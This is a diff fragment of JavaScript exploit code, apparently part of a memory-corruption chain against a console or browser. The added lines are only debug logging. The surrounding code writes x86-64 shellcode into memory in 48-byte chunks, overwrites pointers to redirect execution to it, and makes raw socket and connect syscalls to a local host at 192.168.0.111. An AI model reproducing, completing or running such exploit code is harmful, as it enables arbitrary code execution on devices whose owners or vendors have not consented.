@@ -1036,6 +1036,7 @@ function run(){
                   try{ pool=[]; }catch(e){}
                   plog("X1408S-PARKS-GC","n="+parkRigs.length+" ms=1500");
                   await new Promise(function(resolve){ setTimeout(resolve,1500); });
+                  plog("X1408S-POST-PARKS","gc=done step=shell-write");
                   
                   var wr64only=async function(addr,val){ await rig1.rpc("writeU32", Number(addr&0xffffffffn), Number((addr>>32n)&0xffffffffn), [Number(val&0xffffffffn), Number((val>>32n)&0xffffffffn)]); };
                   var sh=[
@@ -1057,15 +1058,18 @@ function run(){
                     0x49,0xc7,0x43,0x20,0x37,0x13,0x00,0x00,
                     0x31,0xc0,
                     0xc3);
+                  plog("X1408S-POST-PARKS-SHELL","chunks="+Math.ceil(sh.length/48));
                   for(var shOff=0; shOff<sh.length; shOff+=48){
                     var shPart=sh.slice(shOff,shOff+48); while(shPart.length<48) shPart.push(0);
                     await wrChunk(SHELL_UC+BigInt(shOff),shPart);
                   }
                   await wrChunk(NOOP_UC,[0x31,0xc0,0xc3]);
+                  plog("X1408S-POST-PARKS-SHELL-DONE","chunks="+Math.ceil(sh.length/48));
                   await wr64only(P+8n,F);
                   await wr64only(F+0x18n,SHELL_UC);
                   for(var mbz=0; mbz<0x30; mbz+=8) RW.write64(MB+BigInt(mbz),0n);
                   var SADDR=RBUF+0x7d0n, logFd=-1n;
+                  plog("X1408S-POST-PARKS-SOCKET","step=before-syscalls");
                   RW.write8(SADDR,16); RW.write8(SADDR+1n,2); RW.write8(SADDR+2n,0x07); RW.write8(SADDR+3n,0xc8);
                   RW.write8(SADDR+4n,192); RW.write8(SADDR+5n,168); RW.write8(SADDR+6n,0); RW.write8(SADDR+7n,111);
                   doSys(97,2n,1n,0n,0n,0n,pg398++);
@@ -1073,6 +1077,7 @@ function run(){
                   doSys(98,logFd,SADDR,16n,0n,0n,pg398++);
                   var rawConn=RW.read64(SCR);
                   plog("X1408S-LOGSOCK","fd=0x"+logFd.toString(16)+" rv=0x"+rawConn.toString(16));
+                  plog("X1408S-POST-PARKS-SOCKET-DONE","fd=0x"+logFd.toString(16)+" rv=0x"+rawConn.toString(16));
                   if(logFd<0n || rawConn===0xffffffffffffffffn){
                     plog("X1408S-LOGSOCK-RETRY","fd=0x"+logFd.toString(16)+" rv=0x"+rawConn.toString(16));
                     try{
